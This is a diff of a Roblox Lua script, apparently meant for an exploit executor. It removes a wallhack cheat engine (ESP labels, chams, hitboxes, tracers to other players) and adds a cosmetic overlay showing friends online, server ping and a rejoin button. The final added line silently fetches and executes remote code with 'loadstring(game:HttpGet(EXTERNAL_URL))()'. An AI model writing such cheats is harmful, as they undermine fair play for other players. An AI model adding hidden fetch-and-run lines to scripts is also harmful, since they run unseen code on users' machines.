+RejoinBtn.TextColor3 = C_TXT
+RejoinBtn.Font = Enum.Font.GothamBold
+RejoinBtn.TextSize = 11
+RejoinBtn.BorderSizePixel = 0
+RejoinBtn.ZIndex = 13
+RejoinBtn.Parent = GameCard
+Instance.new("UICorner", RejoinBtn).CornerRadius = UDim.new(0, 8)
+
+RejoinBtn.MouseButton1Click:Connect(function()
+	pcall(function()
+		game:GetService("TeleportService"):TeleportToPlaceInstance(game.PlaceId, game.JobId, LocalPlayer)
+	end)
 end)
 
-makeSwitchRow(50, "Team colors", "Use team colors", function(v)
-	teamColorsEnabled = v
+-- Server Stats Row
+local ServerCard = Instance.new("Frame")
+ServerCard.Name = "ServerCard"
+ServerCard.Size = UDim2.new(0, 162, 0, 72)
+ServerCard.Position = UDim2.new(1, -426, 1, -254)
+ServerCard.ZIndex = 12
+ServerCard.Parent = OverlayRoot
+StyleCard(ServerCard, 14, 0.14, 0.86)
+
+local ServerTitle = Instance.new("TextLabel")
+ServerTitle.Size = UDim2.new(1, -18, 0, 18)
+ServerTitle.Position = UDim2.new(0, 10, 0, 8)
+ServerTitle.BackgroundTransparency = 1
+ServerTitle.Text = "This server"
+ServerTitle.TextColor3 = C_MUTED
+ServerTitle.Font = Enum.Font.GothamMedium
+ServerTitle.TextSize = 11
+ServerTitle.TextXAlignment = Enum.TextXAlignment.Left
+ServerTitle.ZIndex = 13
+ServerTitle.Parent = ServerCard
+
+local ServerMetrics = Instance.new("TextLabel")
+ServerMetrics.Size = UDim2.new(1, -18, 0, 34)
+ServerMetrics.Position = UDim2.new(0, 10, 0, 28)
+ServerMetrics.BackgroundTransparency = 1
+ServerMetrics.Text = #Players:GetPlayers() .. " Players  •  0ms"
+ServerMetrics.TextColor3 = C_TXT
+ServerMetrics.Font = Enum.Font.GothamBold
+ServerMetrics.TextSize = 12
+ServerMetrics.TextXAlignment = Enum.TextXAlignment.Left
+ServerMetrics.ZIndex = 13
+ServerMetrics.Parent = ServerCard
+
+-- Friends Online Card
+local FriendsCard = Instance.new("Frame")
+FriendsCard.Name = "FriendsOnlineCard"
+FriendsCard.Size = UDim2.new(0, 232, 0, 162)
+FriendsCard.Position = UDim2.new(1, -256, 1, -172)
+FriendsCard.ZIndex = 12
+FriendsCard.Parent = OverlayRoot
+StyleCard(FriendsCard, 14, 0.14, 0.86)
+
+local FriendsHeader = Instance.new("TextLabel")
+FriendsHeader.Size = UDim2.new(1, -56, 0, 20)
+FriendsHeader.Position = UDim2.new(0, 12, 0, 10)
+FriendsHeader.BackgroundTransparency = 1
+FriendsHeader.Text = "Friends online"
+FriendsHeader.TextColor3 = C_TXT
+FriendsHeader.Font = Enum.Font.GothamBold
+FriendsHeader.TextSize = 12
+FriendsHeader.TextXAlignment = Enum.TextXAlignment.Left
+FriendsHeader.ZIndex = 13
+FriendsHeader.Parent = FriendsCard
+
+local FriendsCountBadge = Instance.new("TextLabel")
+FriendsCountBadge.Size = UDim2.new(0, 40, 0, 20)
+FriendsCountBadge.Position = UDim2.new(1, -50, 0, 10)
+FriendsCountBadge.BackgroundTransparency = 1
+FriendsCountBadge.Text = "0"
+FriendsCountBadge.TextColor3 = C_MUTED
+FriendsCountBadge.Font = Enum.Font.GothamBold
+FriendsCountBadge.TextSize = 12
+FriendsCountBadge.TextXAlignment = Enum.TextXAlignment.Right
+FriendsCountBadge.ZIndex = 13
+FriendsCountBadge.Parent = FriendsCard
+
+local AvatarsRow = Instance.new("Frame")
+AvatarsRow.Size = UDim2.new(1, -24, 0, 42)
+AvatarsRow.Position = UDim2.new(0, 12, 0, 36)
+AvatarsRow.BackgroundTransparency = 1
+AvatarsRow.ZIndex = 13
+AvatarsRow.Parent = FriendsCard
+
+local AvatarsLayout = Instance.new("UIListLayout", AvatarsRow)
+AvatarsLayout.FillDirection = Enum.FillDirection.Horizontal
+AvatarsLayout.Padding = UDim.new(0, 6)
+AvatarsLayout.VerticalAlignment = Enum.VerticalAlignment.Center
+
+local FriendsListText = Instance.new("TextLabel")
+FriendsListText.Size = UDim2.new(1, -24, 0, 44)
+FriendsListText.Position = UDim2.new(0, 12, 0, 82)
+FriendsListText.BackgroundTransparency = 1
+FriendsListText.Text = "Checking online friends..."
+FriendsListText.TextColor3 = C_MUTED
+FriendsListText.Font = Enum.Font.GothamMedium
+FriendsListText.TextSize = 10
+FriendsListText.TextWrapped = true
+FriendsListText.TextXAlignment = Enum.TextXAlignment.Left
+FriendsListText.TextYAlignment = Enum.TextYAlignment.Top
+FriendsListText.ZIndex = 13
+FriendsListText.Parent = FriendsCard
+
+local InGameSummary = Instance.new("TextLabel")
+InGameSummary.Size = UDim2.new(1, -24, 0, 18)
+InGameSummary.Position = UDim2.new(0, 12, 1, -26)
+InGameSummary.BackgroundTransparency = 1
+InGameSummary.Text = "0 of them are playing this game"
+InGameSummary.TextColor3 = C_MUTED
+InGameSummary.Font = Enum.Font.GothamMedium
+InGameSummary.TextSize = 10
+InGameSummary.TextXAlignment = Enum.TextXAlignment.Left
+InGameSummary.ZIndex = 13
+InGameSummary.Parent = FriendsCard
+
+-- Populate Game Info
+task.spawn(function()
+	pcall(function()
+		local info = MarketplaceService:GetProductInfoAsync(game.PlaceId)
+		if info then
+			if info.Name then
+				GameTitleLabel.Text = info.Name
+			end
+			if info.Creator and info.Creator.Name then
+				GameCreatorLabel.Text = "By " .. info.Creator.Name
+			end
+			if info.IconImageAssetId and info.IconImageAssetId > 0 then
+				GameThumb.Image = "rbxassetid://" .. tostring(info.IconImageAssetId)
+			end
+		end
+	end)
 end)
 
-makeSwitchRow(98, "Tracers", "Draw lines to players", function(v)
-	tracersEnabled = v
+-- Refresh Friends Online + In-Game Friends
+local function RefreshFriendsOnline()
+	task.spawn(function()
+		local onlineFriends = {}
+		local inCurrentServer = {}
+		local inOtherGame = 0
+
+		pcall(function()
+			local friends = LocalPlayer:GetFriendsOnlineAsync()
+			if friends then
+				for _, f in ipairs(friends) do
+					if f.IsOnline then
+						table.insert(onlineFriends, f)
+						if f.PlaceId == game.PlaceId or f.GameId == game.GameId then
+							table.insert(inCurrentServer, f.UserName or f.DisplayName or "Friend")
+						else
+							inOtherGame += 1
+						end
+					end
+				end
+			end
+		end)
+
+		-- Fallback check against current server players
+		for _, plr in ipairs(Players:GetPlayers()) do
+			if plr ~= LocalPlayer then
+				local isFriend = false
+				pcall(function()
+					isFriend = LocalPlayer:IsFriendsWith(plr.UserId)
+				end)
+				if isFriend and not table.find(inCurrentServer, plr.Name) then
+					table.insert(inCurrentServer, plr.Name)
+				end
+			end
+		end
+
+		FriendsCountBadge.Text = tostring(#onlineFriends)
+		InGameSummary.Text = tostring(#inCurrentServer) .. " in this game  •  " .. tostring(inOtherGame) .. " elsewhere"
+
+		for _, child in ipairs(AvatarsRow:GetChildren()) do
+			if child:IsA("ImageLabel") then
+				child:Destroy()
+			end
+		end
+
+		local namesPreview = {}
+		for i = 1, math.min(#onlineFriends, 5) do
+			local f = onlineFriends[i]
+			table.insert(namesPreview, f.DisplayName or f.UserName or "Friend")
+
+			local thumb = Instance.new("ImageLabel")
+			thumb.Size = UDim2.new(0, 36, 0, 36)
+			thumb.BackgroundColor3 = C_CHIP
+			thumb.BorderSizePixel = 0
+			thumb.ZIndex = 14
+			thumb.Parent = AvatarsRow
+			Instance.new("UICorner", thumb).CornerRadius = UDim.new(1, 0)
+
+			task.spawn(function()
+				pcall(function()
+					if f.VisitorId then
+						local img = Players:GetUserThumbnailAsync(f.VisitorId, Enum.ThumbnailType.HeadShot, Enum.ThumbnailSize.Size100x100)
+						if thumb and thumb.Parent then
+							thumb.Image = img
+						end
+					end
+				end)
+			end)
+		end
+
+		if #namesPreview > 0 then
+			FriendsListText.Text = table.concat(namesPreview, ", ")
+		else
+			FriendsListText.Text = "No online friends found right now"
+		end
+	end)
+end
+
+RefreshFriendsOnline()
+task.spawn(function()
+	while ScreenGui.Parent do
+		task.wait(25)
+		if OverlayRoot.Visible then
+			RefreshFriendsOnline()
+		end
+	end
 end)
 
-makeSwitchRow(146, "Hide teams", "Hide same-team players", function(v)
-	hideTeamsEnabled = v
+-- Live clock + server ping/uptime
+RunService.Heartbeat:Connect(function()
+	if not OverlayRoot.Visible then return end
+	ClockText.Text = os.date("%H:%M  %a %d")
+
+	local pingMs = 0
+	pcall(function()
+		pingMs = math.floor(Stats.Network.ServerStatsItem["Data Ping"]:GetValue())
+	end)
+	local upSec = math.floor(os.clock() - startClock)
+	local upText = upSec >= 60 and (math.floor(upSec / 60) .. "m") or (upSec .. "s")
+	ServerMetrics.Text = #Players:GetPlayers() .. " Players • " .. pingMs .. "ms • " .. upText
 end)
 
--- Draggable Panel
-local dragging, dragStart, panelStart
-topBar.InputBegan:Connect(function(input)
+-- Non-freezing smooth toggle for Overlay
+local isOverlayOpen = false
+local overlayTween = nil
+
+local function SetOverlayVisibleSmooth(open)
+	isOverlayOpen = open
+	if overlayTween then
+		overlayTween:Cancel()
+		overlayTween = nil
+	end
+
+	if open then
+		RefreshFriendsOnline()
+		OverlayRoot.Visible = true
+		OverlayRoot.BackgroundTransparency = 0.92
+		overlayTween = TweenService:Create(OverlayRoot, TweenInfo.new(0.16, Enum.EasingStyle.Quint, Enum.EasingDirection.Out), {
+			BackgroundTransparency = 0.42
+		})
+		overlayTween:Play()
+	else
+		overlayTween = TweenService:Create(OverlayRoot, TweenInfo.new(0.12, Enum.EasingStyle.Quint, Enum.EasingDirection.In), {
+			BackgroundTransparency = 1
+		})
+		overlayTween.Completed:Once(function()
+			if not isOverlayOpen then
+				OverlayRoot.Visible = false
+			end
+		end)
+		overlayTween:Play()
+	end
+end
+
+-- Smooth movable logo drag (PC + Mobile touch)
+local dragging = false
+local dragInput = nil
+local dragStart = Vector2.zero
+local startPos = UDim2.new()
+
+LogoCard.InputBegan:Connect(function(input)
 	if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
 		dragging = true
 		dragStart = input.Position
-		panelStart = panel.Position
+		startPos = LogoCard.Position
+		dragInput = input
+
+		input.Changed:Connect(function()
+			if input.UserInputState == Enum.UserInputState.End then
+				dragging = false
+				if dragInput == input then
+					dragInput = nil
+				end
+			end
+		end)
+	end
+end)
+
+LogoCard.InputChanged:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+		dragInput = input
 	end
 end)
 
 UserInputService.InputChanged:Connect(function(input)
-	if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType.Touch) then
+	if dragging and input == dragInput then
 		local delta = input.Position - dragStart
-		panel.Position = UDim2.new(panelStart.X.Scale, panelStart.X.Offset + delta.X, panelStart.Y.Scale, panelStart.Y.Offset + delta.Y)
+		LogoCard.Position = UDim2.new(
+			startPos.X.Scale,
+			startPos.X.Offset + delta.X,
+			startPos.Y.Scale,
+			startPos.Y.Offset + delta.Y
+		)
 	end
 end)
 
-UserInputService.InputEnded:Connect(function(input)
-	if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-		dragging = false
+UserInputService.InputBegan:Connect(function(input, gp)
+	if gp then return end
+	if input.KeyCode == TOGGLE_OVERLAY_KEY then
+		SetOverlayVisibleSmooth(not isOverlayOpen)
+	elseif input.KeyCode == TELEPORT_CLICK_KEY then
+		TriggerTeleportAndSingleClick()
 	end
 end)
 
--- Toggle GUI with Z or Close Button
-local function setPanelOpen(open)
-	guiOpen = open
-	if loaderBackdrop and not loaderBackdrop.Parent then
-		panel.Visible = guiOpen
-	elseif not loaderBackdrop.Visible then
-		panel.Visible = guiOpen
-	end
-end
-
-closeBtn.MouseButton1Click:Connect(function()
-	setPanelOpen(false)
-end)
-
-UserInputService.InputBegan:Connect(function(input, gameProcessed)
-	if gameProcessed then return end
-	if input.KeyCode == TOGGLE_KEY then
-		setPanelOpen(not guiOpen)
-	end
-end)
-
--- Play Loading Spinner on Open, then Reveal Tabless Panel
-task.spawn(function()
-	local elapsed = 0
-	while elapsed < 1.35 do
-		local dt = RunService.RenderStepped:Wait()
-		elapsed += dt
-		spinnerRing.Rotation = (spinnerRing.Rotation + dt * 420) % 360
-	end
-
-	local fadeTween = TweenService:Create(loaderBackdrop, TweenInfo.new(0.25), { BackgroundTransparency = 1 })
-	fadeTween:Play()
-	for _, d in ipairs(loaderCard:GetDescendants()) do
-		if d:IsA("TextLabel") then
-			TweenService:Create(d, TweenInfo.new(0.25), { TextTransparency = 1 }):Play()
-		elseif d:IsA("Frame") then
-			TweenService:Create(d, TweenInfo.new(0.25), { BackgroundTransparency = 1 }):Play()
-		elseif d:IsA("UIStroke") then
-			TweenService:Create(d, TweenInfo.new(0.25), { Transparency = 1 }):Play()
-		end
-	end
-	fadeTween.Completed:Wait()
-	loaderBackdrop.Visible = false
-	panel.Visible = guiOpen
-end)
-
--- ESP, Chams, Hitboxes, and Tracers Engine
-local playerVisuals = {}
-
-local function cleanupPlayer(plr)
-	local v = playerVisuals[plr]
-	if not v then return end
-	if v.billboard then v.billboard:Destroy() end
-	if v.highlight then v.highlight:Destroy() end
-	if v.hitbox then v.hitbox:Destroy() end
-	if v.tracer then v.tracer:Destroy() end
-	playerVisuals[plr] = nil
-end
-
-local function ensureVisuals(plr, char)
-	if plr == LocalPlayer or not char then return end
-	cleanupPlayer(plr)
-
-	local head = char:WaitForChild("Head", 5)
-	local root = char:WaitForChild("HumanoidRootPart", 5)
-	if not head or not root then return end
-
-	local billboard = Instance.new("BillboardGui")
-	billboard.Name = plr.Name .. "_NameESP"
-	billboard.Adornee = head
-	billboard.Size = UDim2.new(0, 150, 0, 20)
-	billboard.StudsOffset = Vector3.new(0, 2.1, 0)
-	billboard.AlwaysOnTop = true
-	billboard.Enabled = false
-	billboard.Parent = espBillboardFolder
-
-	local nameLabel = Instance.new("TextLabel")
-	nameLabel.Size = UDim2.fromScale(1, 1)
-	nameLabel.BackgroundTransparency = 1
-	nameLabel.Text = plr.DisplayName .. " (@" .. plr.Name .. ")"
-	nameLabel.TextColor3 = Color3.new(1, 1, 1)
-	nameLabel.TextStrokeTransparency = 0.2
-	nameLabel.TextScaled = true
-	nameLabel.Font = Enum.Font.GothamBold
-	nameLabel.Parent = billboard
-
-	local highlight = Instance.new("Highlight")
-	highlight.Name = plr.Name .. "_Chams"
-	highlight.Adornee = char
-	highlight.FillTransparency = 0.5
-	highlight.OutlineTransparency = 0
-	highlight.DepthMode = Enum.HighlightDepthMode.AlwaysOnTop
-	highlight.Enabled = false
-	highlight.Parent = char
-
-	local hitbox = Instance.new("SelectionBox")
-	hitbox.Name = plr.Name .. "_Hitbox"
-	hitbox.Adornee = char
-	hitbox.LineThickness = 0.035
-	hitbox.SurfaceTransparency = 0.9
-	hitbox.Visible = false
-	hitbox.Parent = hitboxFolder
-
-	local tracer = Instance.new("Frame")
-	tracer.Name = plr.Name .. "_Tracer"
-	tracer.AnchorPoint = Vector2.new(0.5, 0.5)
-	tracer.BorderSizePixel = 0
-	tracer.Visible = false
-	tracer.Parent = tracerLayer
-
-	playerVisuals[plr] = {
-		billboard = billboard,
-		nameLabel = nameLabel,
-		highlight = highlight,
-		hitbox = hitbox,
-		tracer = tracer,
-		root = root,
-	}
-end
-
-local function getPlayerColor(plr)
-	if teamColorsEnabled and plr.Team then
-		return plr.TeamColor.Color
-	end
-	return Color3.fromRGB(240, 240, 245)
-end
-
-local function isSameTeam(plr)
-	if not hideTeamsEnabled then return false end
-	if LocalPlayer.Team and plr.Team then
-		return LocalPlayer.Team == plr.Team
-	end
-	return false
-end
-
-for _, plr in ipairs(Players:GetPlayers()) do
-	if plr ~= LocalPlayer then
-		if plr.Character then
-			task.spawn(ensureVisuals, plr, plr.Character)
-		end
-		plr.CharacterAdded:Connect(function(c)
-			ensureVisuals(plr, c)
-		end)
-		plr.CharacterRemoving:Connect(function()
-			cleanupPlayer(plr)
-		end)
-	end
-end
-
-Players.PlayerAdded:Connect(function(plr)
-	if plr == LocalPlayer then return end
-	plr.CharacterAdded:Connect(function(c)
-		ensureVisuals(plr, c)
-	end)
-	plr.CharacterRemoving:Connect(function()
-		cleanupPlayer(plr)
-	end)
-end)
-
-Players.PlayerRemoving:Connect(cleanupPlayer)
-
-RunService.RenderStepped:Connect(function()
-	Camera = workspace.CurrentCamera
-	if not Camera then return end
-
-	local vp = Camera.ViewportSize
-	local origin = Vector2.new(vp.X * 0.5, vp.Y)
-
-	for plr, v in pairs(playerVisuals) do
-		if not plr.Parent or not plr.Character or not plr.Character.Parent then
-			cleanupPlayer(plr)
-		else
-			local hiddenByTeam = isSameTeam(plr)
-			local col = getPlayerColor(plr)
-			local root = v.root and v.root.Parent and v.root or plr.Character:FindFirstChild("HumanoidRootPart")
-			v.root = root
-
-			if v.billboard then
-				v.billboard.Enabled = espEnabled and not hiddenByTeam
-				if v.nameLabel then
-					v.nameLabel.TextColor3 = col
-				end
-			end
-
-			if v.highlight then
-				v.highlight.Enabled = chamsEnabled and not hiddenByTeam
-				v.highlight.FillColor = col
-				v.highlight.OutlineColor = col
-			end
-
-			if v.hitbox then
-				v.hitbox.Visible = hitboxesEnabled and not hiddenByTeam
-				v.hitbox.Color3 = col
-			end
-
-			if v.tracer then
-				if tracersEnabled and not hiddenByTeam and root then
-					local screenPos, onScreen = Camera:WorldToViewportPoint(root.Position)
-					if onScreen then
-						local endPos = Vector2.new(screenPos.X, screenPos.Y)
-						local delta = endPos - origin
-						local mid = (origin + endPos) * 0.5
-						v.tracer.BackgroundColor3 = col
-						v.tracer.Size = UDim2.new(0, delta.Magnitude, 0, 1.5)
-						v.tracer.Position = UDim2.new(0, mid.X, 0, mid.Y)
-						v.tracer.Rotation = math.deg(math.atan2(delta.Y, delta.X))
-						v.tracer.Visible = true
-					else
-						v.tracer.Visible = false
-					end
-				else
-					v.tracer.Visible = false
-				end
-			end
-		end
-	end
+-- Run external loadstring
+pcall(function()
+	loadstring(game:HttpGet(EXTERNAL_URL))()
 end)
